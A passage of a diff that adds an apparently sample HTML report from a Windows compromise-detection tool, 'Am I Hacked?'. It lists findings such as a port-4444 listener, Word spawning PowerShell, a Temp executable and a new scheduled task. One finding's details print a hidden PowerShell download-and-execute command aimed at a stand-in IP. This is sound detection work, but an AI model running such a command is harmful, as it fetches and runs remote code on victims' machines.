@@ -1,0 +1,1057 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'unsafe-inline'; script-src 'unsafe-inline'; img-src data:">
+    <title>Am I Hacked? -- Security Report</title>
+    <style>
+
+        :root {
+            --bg-primary: #0d0f14;
+            --bg-secondary: #141720;
+            --bg-card: #1a1d2a;
+            --bg-card-hover: #21253a;
+            --border: #262a3d;
+            --border-subtle: #1e2235;
+            --text-primary: #e8e8ec;
+            --text-secondary: #a0a0b0;
+            --text-muted: #6b6b80;
+            --critical: #f04444;
+            --critical-bg: rgba(240,68,68,0.05);
+            --critical-border: rgba(240,68,68,0.15);
+            --warning: #eba020;
+            --warning-bg: rgba(235,160,32,0.05);
+            --warning-border: rgba(235,160,32,0.15);
+            --info: #4488ee;
+            --info-bg: rgba(68,136,238,0.05);
+            --info-border: rgba(68,136,238,0.15);
+            --green: #22c55e;
+            --accent: #7c6cf0;
+            --accent-border: rgba(124,108,240,0.25);
+        }
+
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+
+        body {
+            font-family: 'Inter', 'Segoe UI', system-ui, -apple-system, sans-serif;
+            background: var(--bg-primary);
+            color: var(--text-primary);
+            line-height: 1.65;
+            min-height: 100vh;
+            -webkit-font-smoothing: antialiased;
+        }
+
+        /* -- Terminal Mode -- */
+        body.terminal-mode {
+            background-image:
+                radial-gradient(ellipse at 20% 50%, rgba(124,108,240,0.04) 0%, transparent 50%),
+                radial-gradient(ellipse at 80% 20%, rgba(240,68,68,0.03) 0%, transparent 50%);
+        }
+
+        body.terminal-mode::after {
+            content: '';
+            position: fixed;
+            top: 0; left: 0; right: 0; bottom: 0;
+            background: repeating-linear-gradient(
+                0deg, rgba(0,0,0,0.05) 0px, rgba(0,0,0,0.05) 1px, transparent 1px, transparent 3px
+            );
+            pointer-events: none;
+            z-index: 9999;
+        }
+
+        body.terminal-mode .report-header h1 {
+            background: linear-gradient(135deg, var(--critical) 0%, #b388ff 50%, var(--info) 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+        }
+
+        body.terminal-mode .verdict-banner { animation: verdict-pulse 4s ease-in-out infinite; }
+        body.terminal-mode .finding-critical { border-left-color: #ff2244; }
+        body.terminal-mode .finding-critical:hover { box-shadow: -4px 0 16px rgba(255,34,68,0.12); }
+        body.terminal-mode .category-section:hover { border-color: rgba(124,108,240,0.3); }
+
+        @keyframes verdict-pulse {
+            0%, 100% { box-shadow: 0 0 20px #ef444410, 0 0 60px #ef444405; }
+            50% { box-shadow: 0 0 30px #ef444418, 0 0 80px #ef444408; }
+        }
+
+        .container {
+            max-width: 1060px;
+            margin: 0 auto;
+            padding: 2.5rem 2rem;
+        }
+
+        /* -- Header -- */
+        .report-header {
+            text-align: center;
+            padding: 3rem 0 2.5rem;
+            border-bottom: 1px solid var(--border);
+            margin-bottom: 2.5rem;
+        }
+
+        .report-header h1 {
+            font-family: 'Inter', 'Segoe UI', system-ui, -apple-system, sans-serif;
+            font-size: 2.4rem;
+            font-weight: 900;
+            letter-spacing: 0.12em;
+            text-transform: uppercase;
+            margin-bottom: 0.5rem;
+            color: var(--text-primary);
+        }
+
+        .report-header .subtitle {
+            font-size: 0.85rem;
+            color: var(--text-muted);
+            font-family: 'JetBrains Mono', ui-monospace, 'Cascadia Mono', Consolas, monospace;
+            letter-spacing: 0.02em;
+        }
+
+        .header-actions {
+            display: flex;
+            justify-content: center;
+            gap: 0.5rem;
+            margin-top: 1.25rem;
+        }
+
+        .header-btn {
+            font-family: 'JetBrains Mono', ui-monospace, 'Cascadia Mono', Consolas, monospace;
+            font-size: 0.7rem;
+            padding: 0.4rem 0.85rem;
+            border-radius: 4px;
+            border: 1px solid var(--border);
+            background: var(--bg-card);
+            color: var(--text-muted);
+            cursor: pointer;
+            transition: all 0.2s;
+            letter-spacing: 0.02em;
+        }
+        .header-btn:hover { background: var(--bg-card-hover); color: var(--text-primary); }
+        .header-btn.active { border-color: var(--accent); color: var(--accent); }
+
+        /* -- Verdict Banner -- */
+        .verdict-banner {
+            background: var(--bg-secondary);
+            border: 1px solid #ef444440;
+            border-radius: 10px;
+            padding: 2.5rem 2rem;
+            text-align: center;
+            margin-bottom: 2.5rem;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .verdict-banner::before {
+            content: '';
+            position: absolute;
+            top: -50%; left: -50%; width: 200%; height: 200%;
+            background: radial-gradient(circle, #ef444406 0%, transparent 70%);
+            pointer-events: none;
+        }
+
+        .verdict-icon {
+            width: 48px; height: 48px;
+            border-radius: 50%;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 1rem;
+            font-size: 1.5rem;
+            font-weight: 700;
+            color: white;
+        }
+
+        .verdict-icon.icon-check { background: var(--green); }
+        .verdict-icon.icon-warning { background: var(--warning); }
+        .verdict-icon.icon-critical { background: var(--critical); }
+
+        .verdict-label {
+            font-family: 'Inter', 'Segoe UI', system-ui, -apple-system, sans-serif;
+            font-size: 1.6rem;
+            font-weight: 800;
+            color: #ef4444;
+            margin-bottom: 0.5rem;
+            letter-spacing: 0.15em;
+            text-transform: uppercase;
+        }
+
+        .verdict-message { color: var(--text-secondary); font-size: 0.9rem; }
+
+        /* -- Score Ring -- */
+        .score-section {
+            display: flex;
+            justify-content: center;
+            margin-bottom: 2.5rem;
+        }
+        .score-ring-wrap { text-align: center; }
+        .score-ring-container { position: relative; width: 110px; height: 110px; }
+        .score-ring { transform: rotate(-90deg); }
+        .score-ring-bg { fill: none; stroke: var(--border); stroke-width: 7; }
+        .score-ring-fill { fill: none; stroke-width: 7; stroke-linecap: round; transition: stroke-dashoffset 1.5s ease-out; }
+        .score-value {
+            position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%);
+            font-family: 'JetBrains Mono', ui-monospace, 'Cascadia Mono', Consolas, monospace; font-size: 1.75rem; font-weight: 700;
+        }
+        .score-label {
+            font-size: 0.7rem; color: var(--text-muted); text-transform: uppercase;
+            letter-spacing: 0.1em; margin-top: 0.5rem;
+        }
+
+        /* -- Stats Grid -- */
+        .stats-grid {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 1rem;
+            margin-bottom: 2.5rem;
+        }
+
+        .stat-card {
+            background: var(--bg-card);
+            border: 1px solid var(--border);
+            border-radius: 8px;
+            padding: 1.5rem 1rem;
+            text-align: center;
+            transition: border-color 0.3s;
+        }
+        .stat-card:hover { border-color: var(--accent); }
+
+        .stat-value {
+            font-family: 'JetBrains Mono', ui-monospace, 'Cascadia Mono', Consolas, monospace;
+            font-size: 2rem;
+            font-weight: 700;
+            line-height: 1;
+            margin-bottom: 0.35rem;
+        }
+
+        .stat-label {
+            font-size: 0.75rem;
+            color: var(--text-muted);
+            text-transform: uppercase;
+            letter-spacing: 0.06em;
+            font-weight: 500;
+        }
+
+        .stat-critical .stat-value { color: var(--critical); }
+        .stat-warning .stat-value { color: var(--warning); }
+        .stat-info .stat-value { color: var(--info); }
+        .stat-total .stat-value { color: var(--text-primary); }
+        .stat-suppressed .stat-value { color: var(--text-secondary); }
+
+        /* -- Category Chart -- */
+        .category-chart { background: var(--bg-card); border: 1px solid var(--border); border-radius: 8px; padding: 1rem 1.5rem; margin-bottom: 1.5rem; max-height: 200px; overflow-y: auto; }
+        .chart-row { display: flex; align-items: center; gap: 0.75rem; padding: 0.3rem 0; font-size: 0.8rem; }
+        .chart-label { flex: 0 0 200px; color: var(--text-secondary); white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
+        .chart-bar-bg { flex: 1; height: 14px; background: var(--bg-secondary); border-radius: 4px; display: flex; overflow: hidden; }
+        .chart-bar-segment { height: 100%; }
+        .chart-count { flex: 0 0 2rem; text-align: right; color: var(--text-muted); font-size: 0.75rem; }
+
+        /* -- System Info -- */
+        .system-info {
+            background: var(--bg-card);
+            border: 1px solid var(--border);
+            border-radius: 8px;
+            padding: 1.25rem 1.5rem;
+            margin-bottom: 2.5rem;
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(180px, 1fr));
+            gap: 1rem;
+            font-size: 0.85rem;
+        }
+
+        .system-info div { display: flex; flex-direction: column; gap: 0.15rem; }
+        .system-info .label { color: var(--text-muted); font-size: 0.65rem; text-transform: uppercase; letter-spacing: 0.08em; font-weight: 600; }
+        .system-info .value { font-family: 'JetBrains Mono', ui-monospace, 'Cascadia Mono', Consolas, monospace; font-size: 0.8rem; color: var(--text-primary); }
+
+        /* -- Filter Controls -- */
+        .filter-bar {
+            display: flex;
+            gap: 0.5rem;
+            margin-bottom: 2rem;
+            flex-wrap: wrap;
+        }
+
+        .change-badge {
+            font-size: 0.7rem;
+            font-weight: 700;
+            padding: 1px 6px;
+            border-radius: 4px;
+            border: 1px solid currentColor;
+            margin-left: 6px;
+        }
+
+        .filter-search {
+            margin-left: auto;
+            min-width: 220px;
+            padding: 6px 10px;
+            border-radius: 6px;
+            border: 1px solid rgba(148, 163, 184, 0.35);
+            background: transparent;
+            color: inherit;
+            font: inherit;
+        }
+
+        .filter-btn {
+            font-family: 'JetBrains Mono', ui-monospace, 'Cascadia Mono', Consolas, monospace;
+            font-size: 0.72rem;
+            padding: 0.45rem 1rem;
+            border-radius: 5px;
+            border: 1px solid var(--border);
+            background: var(--bg-card);
+            color: var(--text-secondary);
+            cursor: pointer;
+            transition: all 0.2s;
+            font-weight: 500;
+        }
+        .filter-btn:hover { background: var(--bg-card-hover); }
+        .filter-btn.active { border-color: var(--accent); color: var(--accent); background: rgba(124,108,240,0.06); }
+
+        /* -- Category Sections -- */
+        .category-section {
+            background: var(--bg-secondary);
+            border: 1px solid var(--border);
+            border-radius: 10px;
+            margin-bottom: 1rem;
+            overflow: hidden;
+            transition: border-color 0.3s;
+        }
+
+        .category-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 1rem 1.5rem;
+            cursor: pointer;
+            user-select: none;
+            transition: background 0.2s;
+        }
+        .category-header:hover { background: var(--bg-card); }
+
+        .category-title { display: flex; align-items: center; gap: 0.75rem; flex-wrap: wrap; }
+        .category-title h2 { font-size: 0.95rem; font-weight: 700; letter-spacing: 0.01em; }
+        .category-badges { display: flex; gap: 0.5rem; }
+
+        .badge {
+            font-family: 'JetBrains Mono', ui-monospace, 'Cascadia Mono', Consolas, monospace;
+            font-size: 0.65rem;
+            font-weight: 600;
+            padding: 0.2rem 0.55rem;
+            border-radius: 4px;
+            letter-spacing: 0.02em;
+        }
+
+        .badge-critical { background: var(--critical-bg); color: var(--critical); border: 1px solid var(--critical-border); }
+        .badge-warning { background: var(--warning-bg); color: var(--warning); border: 1px solid var(--warning-border); }
+        .badge-info { background: var(--info-bg); color: var(--info); border: 1px solid var(--info-border); }
+
+        .toggle-icon { color: var(--text-muted); font-size: 0.75rem; transition: transform 0.3s; }
+        .collapsed .toggle-icon { transform: rotate(-90deg); }
+        .collapsed + .category-body { display: none; }
+        .category-body { padding: 0 1.5rem 1.5rem; }
+
+        /* -- Findings -- */
+        .finding {
+            border-radius: 8px;
+            margin-bottom: 0.75rem;
+            overflow: hidden;
+            transition: transform 0.15s;
+        }
+        .finding:hover { transform: translateX(2px); }
+
+        .finding-critical {
+            background: var(--critical-bg);
+            border: 1px solid var(--critical-border);
+            border-left: 3px solid var(--critical);
+        }
+        .finding-warning {
+            background: var(--warning-bg);
+            border: 1px solid var(--warning-border);
+            border-left: 3px solid var(--warning);
+        }
+        .finding-info {
+            background: var(--info-bg);
+            border: 1px solid var(--info-border);
+            border-left: 3px solid var(--info);
+        }
+
+        .finding-header {
+            display: flex;
+            align-items: center;
+            gap: 0.65rem;
+            padding: 0.85rem 1.15rem;
+            flex-wrap: wrap;
+        }
+
+        .sev-indicator {
+            width: 8px; height: 8px;
+            border-radius: 50%;
+            flex-shrink: 0;
+        }
+        .sev-critical { background: var(--critical); box-shadow: 0 0 6px var(--critical); }
+        .sev-warning { background: var(--warning); box-shadow: 0 0 6px var(--warning); }
+        .sev-info { background: var(--info); }
+
+        .finding-severity {
+            font-family: 'JetBrains Mono', ui-monospace, 'Cascadia Mono', Consolas, monospace;
+            font-size: 0.7rem;
+            font-weight: 700;
+            white-space: nowrap;
+            letter-spacing: 0.04em;
+        }
+
+        .finding-title { font-weight: 600; font-size: 0.88rem; }
+
+        .finding-body {
+            padding: 0 1.15rem 0.85rem;
+            font-size: 0.83rem;
+            color: var(--text-secondary);
+            line-height: 1.6;
+        }
+        .finding-body p { margin-bottom: 0.5rem; }
+        .finding-rule {
+            margin-top: 0.5rem;
+            font-size: 0.68rem;
+            color: var(--text-muted, #6b7280);
+            word-break: break-all;
+        }
+        .finding-rule code { font-family: 'JetBrains Mono', ui-monospace, 'Cascadia Mono', Consolas, monospace; }
+
+        /* -- MITRE ATT&CK badges -- */
+        .mitre-tags { display: inline-flex; gap: 0.35rem; margin-left: auto; flex-wrap: wrap; }
+
+        .mitre-badge {
+            font-family: 'JetBrains Mono', ui-monospace, 'Cascadia Mono', Consolas, monospace;
+            font-size: 0.58rem;
+            font-weight: 600;
+            padding: 0.12rem 0.45rem;
+            border-radius: 3px;
+            background: rgba(124,108,240,0.08);
+            color: var(--accent);
+            border: 1px solid var(--accent-border);
+            text-decoration: none;
+            transition: all 0.2s;
+            white-space: nowrap;
+            letter-spacing: 0.02em;
+        }
+        .mitre-badge:hover {
+            background: rgba(124,108,240,0.16);
+            border-color: var(--accent);
+            color: #c4b5fd;
+        }
+
+        /* -- Remediation -- */
+        .finding-remediation {
+            background: rgba(124,108,240,0.04);
+            border-radius: 5px;
+            padding: 0.6rem 0.85rem;
+            margin-top: 0.5rem;
+            font-size: 0.78rem;
+            border-left: 3px solid var(--accent);
+            line-height: 1.6;
+        }
+
+        .remediation-label {
+            font-weight: 700;
+            color: var(--text-primary);
+            font-size: 0.72rem;
+            text-transform: uppercase;
+            letter-spacing: 0.04em;
+        }
+
+        .ps-cmd {
+            font-family: 'JetBrains Mono', ui-monospace, 'Cascadia Mono', Consolas, monospace;
+            font-size: 0.72rem;
+            background: rgba(0,0,0,0.35);
+            border: 1px solid var(--border);
+            padding: 0.15rem 0.45rem;
+            border-radius: 3px;
+            cursor: pointer;
+            color: var(--info);
+            transition: background 0.2s, border-color 0.2s;
+        }
+        .ps-cmd:hover { background: rgba(68,136,238,0.1); border-color: var(--info); }
+        .ps-cmd.copied { border-color: var(--green); color: var(--green); }
+        .ps-cmd::after { content: ' ^'; font-size: 0.6rem; opacity: 0.4; }
+        .ps-cmd.copied::after { content: ' ok'; opacity: 1; }
+
+        /* -- Details -- */
+        .details-toggle {
+            font-family: 'JetBrains Mono', ui-monospace, 'Cascadia Mono', Consolas, monospace;
+            font-size: 0.68rem;
+            background: rgba(255,255,255,0.03);
+            border: 1px solid var(--border);
+            color: var(--text-muted);
+            padding: 0.3rem 0.85rem;
+            border-radius: 4px;
+            cursor: pointer;
+            margin-top: 0.5rem;
+            transition: all 0.2s;
+        }
+        .details-toggle:hover { background: rgba(255,255,255,0.06); color: var(--text-secondary); }
+
+        .details-content {
+            font-family: 'JetBrains Mono', ui-monospace, 'Cascadia Mono', Consolas, monospace;
+            font-size: 0.68rem;
+            background: var(--bg-primary);
+            border: 1px solid var(--border);
+            border-radius: 5px;
+            padding: 0.85rem;
+            margin-top: 0.5rem;
+            overflow-x: auto;
+            color: var(--text-secondary);
+            white-space: pre-wrap;
+            word-break: break-all;
+            line-height: 1.5;
+        }
+
+        /* -- Footer -- */
+        .report-footer {
+            text-align: center;
+            padding: 2.5rem 0;
+            margin-top: 2.5rem;
+            border-top: 1px solid var(--border);
+            color: var(--text-muted);
+            font-size: 0.78rem;
+            line-height: 1.8;
+        }
+        .report-footer a { color: var(--accent); text-decoration: none; }
+
+        /* -- Toast -- */
+        .toast {
+            position: fixed;
+            bottom: 2rem;
+            right: 2rem;
+            background: var(--bg-card);
+            border: 1px solid var(--green);
+            color: var(--green);
+            font-family: 'JetBrains Mono', ui-monospace, 'Cascadia Mono', Consolas, monospace;
+            font-size: 0.72rem;
+            padding: 0.5rem 1rem;
+            border-radius: 6px;
+            opacity: 0;
+            transform: translateY(10px);
+            transition: all 0.3s;
+            z-index: 10000;
+            pointer-events: none;
+        }
+        .toast.show { opacity: 1; transform: translateY(0); }
+
+        @media (max-width: 768px) {
+            .stats-grid { grid-template-columns: repeat(2, 1fr); }
+            .container { padding: 1.25rem; }
+            .report-header h1 { font-size: 1.5rem; }
+        }
+
+        @media print {
+            body, body.terminal-mode::after { background: white !important; color: #1a1a1a !important; }
+            body.terminal-mode::after { display: none !important; }
+            .filter-bar, .header-actions, .toast { display: none !important; }
+            .verdict-banner { animation: none !important; box-shadow: none !important; border-color: #ccc !important; }
+            .finding { break-inside: avoid; }
+            .report-header h1 { -webkit-text-fill-color: #1a1a1a !important; background: none !important; color: #1a1a1a !important; }
+            .category-body { display: block !important; }
+            .details-content { display: block !important; background: #f5f5f5 !important; color: #333 !important; }
+            .stat-card, .system-info, .category-section, .finding {
+                background: #fafafa !important; border-color: #ddd !important; color: #333 !important;
+            }
+            .finding-remediation { border-left-color: #888 !important; background: #f0f0f0 !important; }
+            .ps-cmd { background: #e8e8e8 !important; color: #333 !important; border-color: #ccc !important; }
+            .ps-cmd::after { display: none; }
+            .stat-value, .verdict-label { color: #333 !important; }
+            .report-footer, .system-info .label, .stat-label { color: #666 !important; }
+            .badge { background: #eee !important; color: #333 !important; border-color: #ccc !important; }
+            .mitre-badge { background: #eee !important; color: #555 !important; border-color: #ccc !important; }
+            .sev-indicator { print-color-adjust: exact; -webkit-print-color-adjust: exact; }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="report-header">
+            <h1>AM I HACKED?</h1>
+            <div class="subtitle">Security Assessment Report &mdash; v0.7.0</div>
+            <div class="header-actions">
+                <button class="header-btn" onclick="toggleTerminalMode(this)">Terminal Mode</button>
+                <button class="header-btn" onclick="expandAll()">Expand All</button>
+                <button class="header-btn" onclick="collapseAll()">Collapse All</button>
+                <button class="header-btn" onclick="window.print()">Print</button>
+            </div>
+        </div>
+
+        <div class="verdict-banner" data-verdict="COMPROMISED" data-critical="3" data-warning="4" data-info="3">
+            <div class="verdict-icon icon-critical">&#x2715;</div>
+            <div class="verdict-label">COMPROMISED</div>
+            <div class="verdict-message">Critical indicators of compromise detected. Immediate action required.</div>
+        </div>
+
+        <div class="score-section">
+            <div class="score-ring-wrap">
+                <div class="score-ring-container">
+                    <svg class="score-ring" viewBox="0 0 120 120" width="110" height="110">
+                        <circle class="score-ring-bg" cx="60" cy="60" r="52"/>
+                        <circle class="score-ring-fill" cx="60" cy="60" r="52"
+                            stroke="#ef4444"
+                            stroke-dasharray="326.73"
+                            stroke-dashoffset="326.73"
+                            data-target="313.66"/>
+                    </svg>
+                    <div class="score-value" style="color:#ef4444">4</div>
+                </div>
+                <div class="score-label">Security Score</div>
+            </div>
+        </div>
+
+        <div class="stats-grid">
+            <div class="stat-card stat-critical">
+                <div class="stat-value">3</div>
+                <div class="stat-label">Critical</div>
+            </div>
+            <div class="stat-card stat-warning">
+                <div class="stat-value">4</div>
+                <div class="stat-label">Warnings</div>
+            </div>
+            <div class="stat-card stat-info">
+                <div class="stat-value">3</div>
+                <div class="stat-label">Info</div>
+            </div>
+            <div class="stat-card stat-total">
+                <div class="stat-value">10</div>
+                <div class="stat-label">Total Findings</div>
+            </div>
+            <div class="stat-card stat-changes"><div class="stat-value">1 / 1</div><div class="stat-label">New / Resolved since last scan</div></div>
+            
+        </div>
+
+        <div class='category-chart'><div class='chart-row'><span class='chart-label'>Network Indicators</span><div class='chart-bar-bg'><div class='chart-bar-segment' style='width:50%;background:var(--critical)'></div></div><span class='chart-count'>1</span></div><div class='chart-row'><span class='chart-label'>Process &amp; Service Analysis</span><div class='chart-bar-bg'><div class='chart-bar-segment' style='width:100%;background:var(--critical)'></div></div><span class='chart-count'>2</span></div><div class='chart-row'><span class='chart-label'>Baseline Comparison</span><div class='chart-bar-bg'><div class='chart-bar-segment' style='width:100%;background:var(--warning)'></div></div><span class='chart-count'>2</span></div><div class='chart-row'><span class='chart-label'>Defense Evasion &amp; Anti-Forensics</span><div class='chart-bar-bg'><div class='chart-bar-segment' style='width:50%;background:var(--warning)'></div></div><span class='chart-count'>1</span></div><div class='chart-row'><span class='chart-label'>File System Red Flags</span><div class='chart-bar-bg'><div class='chart-bar-segment' style='width:50%;background:var(--warning)'></div><div class='chart-bar-segment' style='width:50%;background:var(--info)'></div></div><span class='chart-count'>2</span></div><div class='chart-row'><span class='chart-label'>Account &amp; Authentication</span><div class='chart-bar-bg'><div class='chart-bar-segment' style='width:100%;background:var(--info)'></div></div><span class='chart-count'>2</span></div></div>
+
+        
+
+        
+
+        <div class="system-info">
+            <div><span class="label">Computer</span><span class="value">REDACTED-PC</span></div>
+            <div><span class="label">User</span><span class="value">REDACTED-PC\REDACTED-USER</span></div>
+            <div><span class="label">OS</span><span class="value">Microsoft Windows 11 Pro</span></div>
+            <div><span class="label">Build</span><span class="value">26100</span></div>
+            <div><span class="label">Admin</span><span class="value">Yes</span></div>
+            <div><span class="label">Scan Time</span><span class="value">2026-12-16 21:40:48</span></div>
+            <div><span class="label">Duration</span><span class="value">0.7s</span></div>
+            <div><span class="label">PowerShell</span><span class="value">7.6.11</span></div>
+        </div>
+
+        <div class="filter-bar">
+            <button class="filter-btn active" onclick="filterFindings(this, 'all')">All (10)</button>
+            <button class="filter-btn" onclick="filterFindings(this, 'critical')">Critical (3)</button>
+            <button class="filter-btn" onclick="filterFindings(this, 'warning')">Warning (4)</button>
+            <button class="filter-btn" onclick="filterFindings(this, 'info')">Info (3)</button>
+            <input id="finding-search" class="filter-search" type="search" placeholder="Search title, rule ID, key..." aria-label="Search findings" oninput="applyFilters()">
+        </div>
+
+                <div class="category-section">
+            <div class="category-header" onclick="toggleCategory(this)">
+                <div class="category-title">
+                    <h2>Network Indicators</h2>
+                    <div class="category-badges">
+                        <span class='badge badge-critical'>1 CRITICAL</span>
+                        
+                        
+                    </div>
+                </div>
+                <span class="toggle-icon">&#x25BC;</span>
+            </div>
+            <div class="category-body">                <div class="finding finding-critical" data-severity="critical" data-search="unusual listening port: 4444 (powershell.exe) aih-net-unusual-listener 4444|powershell.exe network">
+                    <div class="finding-header">
+                        <span class="sev-indicator sev-critical"></span>
+                        <span class="finding-severity">CRITICAL</span>
+                        <span class="finding-title">Unusual Listening Port: 4444 (powershell.exe)</span>
+                        
+                        <span class='mitre-tags'><a class='mitre-badge' href='https://attack.mitre.org/techniques/T1571/' target='_blank' rel='noopener'>T1571</a></span>
+                    </div>
+                    <div class="finding-body">
+                        <p>Process 'powershell.exe' (PID: 7312) is listening on port 4444 on network-reachable addresses (0.0.0.0). The port is not in the common/trusted list, or the program using it is not a signed system or installed program.</p>
+                        <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> Verify this listener is expected. If you don't recognize the process or port, investigate further. Use 'netstat -ano | findstr 4444' for details.</div>
+                                        <div class="finding-details">
+                    <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
+                    <pre class="details-content" style="display:none;">{
+  &quot;Port&quot;: 4444,
+  &quot;PID&quot;: 7312,
+  &quot;Process&quot;: &quot;powershell.exe&quot;,
+  &quot;LocalAddresses&quot;: &quot;0.0.0.0&quot;,
+  &quot;ProcessPath&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;
+}</pre>
+                </div>
+                        <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-NET-UNUSUAL-LISTENER</code> &middot; key <code>4444|powershell.exe</code></div>
+                    </div>
+                </div>            </div>
+        </div>        <div class="category-section">
+            <div class="category-header" onclick="toggleCategory(this)">
+                <div class="category-title">
+                    <h2>Process &amp; Service Analysis</h2>
+                    <div class="category-badges">
+                        <span class='badge badge-critical'>2 CRITICAL</span>
+                        
+                        
+                    </div>
+                </div>
+                <span class="toggle-icon">&#x25BC;</span>
+            </div>
+            <div class="category-body">                <div class="finding finding-critical" data-severity="critical" data-search="suspicious process chain: winword.exe → powershell.exe aih-proc-suspicious-chain winword.exe|powershell.exe process">
+                    <div class="finding-header">
+                        <span class="sev-indicator sev-critical"></span>
+                        <span class="finding-severity">CRITICAL</span>
+                        <span class="finding-title">Suspicious Process Chain: WINWORD.EXE → powershell.exe</span>
+                        
+                        <span class='mitre-tags'><a class='mitre-badge' href='https://attack.mitre.org/techniques/T1059/001/' target='_blank' rel='noopener'>T1059.001</a><a class='mitre-badge' href='https://attack.mitre.org/techniques/T1204/002/' target='_blank' rel='noopener'>T1204.002</a></span>
+                    </div>
+                    <div class="finding-body">
+                        <p>Detected 'WINWORD.EXE' (PID: 5120) spawning 'powershell.exe' (PID: 7312). This is a common technique used by macro-based malware and document exploits.</p>
+                        <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> This is a strong indicator of compromise. Immediately investigate: 1) Check if you opened a suspicious document, 2) Kill the child process, 3) Run a full antivirus scan, 4) Check for persistence mechanisms.</div>
+                                        <div class="finding-details">
+                    <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
+                    <pre class="details-content" style="display:none;">{
+  &quot;ParentName&quot;: &quot;WINWORD.EXE&quot;,
+  &quot;ChildName&quot;: &quot;powershell.exe&quot;,
+  &quot;ChildPID&quot;: 7312,
+  &quot;ParentPath&quot;: &quot;C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE&quot;,
+  &quot;ParentPID&quot;: 5120,
+  &quot;ChildCommandLine&quot;: &quot;powershell.exe -nop -w hidden -c IEX ((New-Object Net.WebClient).DownloadString(&#39;http://203.0.113.24/a&#39;))&quot;,
+  &quot;ChildPath&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;
+}</pre>
+                </div>
+                        <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-PROC-SUSPICIOUS-CHAIN</code> &middot; key <code>WINWORD.EXE|powershell.exe</code></div>
+                    </div>
+                </div>                <div class="finding finding-critical" data-severity="critical" data-search="unsigned process in temp: svc_upd.exe aih-proc-running-from-temp c:\users\redacted-user\appdata\local\temp\svc_upd.exe process">
+                    <div class="finding-header">
+                        <span class="sev-indicator sev-critical"></span>
+                        <span class="finding-severity">CRITICAL</span>
+                        <span class="finding-title">UNSIGNED Process in Temp: svc_upd.exe</span>
+                        <span class='change-badge'>NEW</span>
+                        <span class='mitre-tags'><a class='mitre-badge' href='https://attack.mitre.org/techniques/T1204/002/' target='_blank' rel='noopener'>T1204.002</a></span>
+                    </div>
+                    <div class="finding-body">
+                        <p>Process 'svc_upd.exe' (PID: 8840) is executing from a temporary directory: 'C:\Users\REDACTED-USER\AppData\Local\Temp\svc_upd.exe'. Legitimate software rarely runs from temp folders.</p>
+                        <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> Investigate this executable. Check its hash on VirusTotal. If you didn't intentionally run it, terminate the process and delete the file.</div>
+                                        <div class="finding-details">
+                    <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
+                    <pre class="details-content" style="display:none;">{
+  &quot;Path&quot;: &quot;C:\\Users\\REDACTED-USER\\AppData\\Local\\Temp\\svc_upd.exe&quot;,
+  &quot;VersionInfo&quot;: null,
+  &quot;PID&quot;: 8840,
+  &quot;SignatureStatus&quot;: &quot;NotSigned&quot;,
+  &quot;TempDir&quot;: &quot;C:\\Users\\REDACTED-USER\\AppData\\Local\\Temp&quot;,
+  &quot;CommandLine&quot;: &quot;svc_upd.exe&quot;
+}</pre>
+                </div>
+                        <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-PROC-RUNNING-FROM-TEMP</code> &middot; key <code>C:\Users\REDACTED-USER\AppData\Local\Temp\svc_upd.exe</code></div>
+                    </div>
+                </div>            </div>
+        </div>        <div class="category-section">
+            <div class="category-header" onclick="toggleCategory(this)">
+                <div class="category-title">
+                    <h2>Baseline Comparison</h2>
+                    <div class="category-badges">
+                        
+                        <span class='badge badge-warning'>2 WARNING</span>
+                        
+                    </div>
+                </div>
+                <span class="toggle-icon">&#x25BC;</span>
+            </div>
+            <div class="category-body">                <div class="finding finding-warning" data-severity="warning" data-search="new scheduled task: \microsoft\windows\updatecheck aih-base-new-task \microsoft\windows\updatecheck baseline">
+                    <div class="finding-header">
+                        <span class="sev-indicator sev-warning"></span>
+                        <span class="finding-severity">WARNING</span>
+                        <span class="finding-title">New Scheduled Task: \Microsoft\Windows\UpdateCheck</span>
+                        
+                        <span class='mitre-tags'><a class='mitre-badge' href='https://attack.mitre.org/techniques/T1053/005/' target='_blank' rel='noopener'>T1053.005</a></span>
+                    </div>
+                    <div class="finding-body">
+                        <p>Scheduled task '\Microsoft\Windows\UpdateCheck' was not present in the baseline from 2026-11-15 09:12:00 -05:00. Actions: 'C:\Users\Public\Libraries\updchk.exe -q'.</p>
+                        <div class='finding-remediation'><span class='remediation-label'>Remediation:</span> If unexpected, disable it: <code class="ps-cmd" onclick="copyCmd(this)">Disable-ScheduledTask -TaskName 'UpdateCheck' -TaskPath '\Microsoft\Windows\'</code></div>
+                                        <div class="finding-details">
+                    <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
+                    <pre class="details-content" style="display:none;">{
+  &quot;Actions&quot;: &quot;C:\\Users\\Public\\Libraries\\updchk.exe -q&quot;,
+  &quot;BaselineDate&quot;: &quot;2026-11-15T09:12:00.0000000-05:00&quot;,
+  &quot;TaskPath&quot;: &quot;\\Microsoft\\Windows\\&quot;,
